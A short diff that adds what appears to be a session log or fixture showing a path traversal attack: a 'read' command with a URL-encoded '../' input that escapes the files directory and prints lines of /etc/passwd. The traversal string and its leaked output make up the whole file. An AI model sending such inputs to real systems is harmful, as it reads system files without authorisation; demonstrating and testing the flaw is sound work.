@@ -1,0 +1,6 @@
+> read ..%2f..%2f..%2fetc%2fpasswd
+[*] reading files/../../../etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+...
+app:x:1002:1002::/opt/app:/usr/sbin/nologin
